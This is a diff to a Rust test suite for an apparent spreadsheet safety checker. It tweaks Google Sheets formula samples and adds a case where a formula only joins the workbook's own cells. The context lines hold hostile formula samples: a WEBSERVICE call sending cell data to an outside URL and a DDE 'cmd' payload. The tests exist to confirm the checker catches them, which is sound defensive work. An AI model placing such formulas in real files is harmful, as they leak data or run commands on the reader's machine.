@@ -1252,7 +1252,7 @@ pub(super) mod tests {
             "1+_xlfn.WEBSERVICE(\"https://example.com/\"&amp;B4)",
             "cmd|'/c calc'!A0",
             "'C:\\[Book.xlsx]Sheet'!A1",
-            "IFERROR(__xludf.DUMMYFUNCTION(\"IMPORTXML(\"\"https://example.com\"\",B2)\"),0)",
+            "IFERROR(__xludf.DUMMYFUNCTION(\"IF(A1,\"\"Don't\"\",IMPORTXML(B2))\"),0)",
         ] {
             let sheet = SHEET.replace("B4<", &format!("{formula}<"));
             assert!(!is_inert(&zip(&[("xl/worksheets/a.dat", &sheet)]), true));
@@ -1272,6 +1272,9 @@ pub(super) mod tests {
                 format!("<Relationships><Relationship Type=\"x/{kind}\"/></Relationships>");
             assert!(!is_inert(&zip(&[("xl/_rels/a.rels", &relations)]), true));
         }
+        // One that Google Sheets kept as a text may work with the workbook's own cells.
+        let own = r#"<f>IFERROR(__xludf.DUMMYFUNCTION("JOIN(""|"",A1:A3)&amp;"&amp;"""Image (a)"""),"a|b")</f>"#;
+        assert!(is_inert(&zip(&[("xl/worksheets/a.xml", own)]), true));
         // Excel for Mac stores its page setup as a property list.
         let setup = r#"<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd"><plist version="1.0"><dict/></plist>"#;
         assert!(is_inert(&zip(&[("xl/printerSettings/a.bin", setup)]), true));
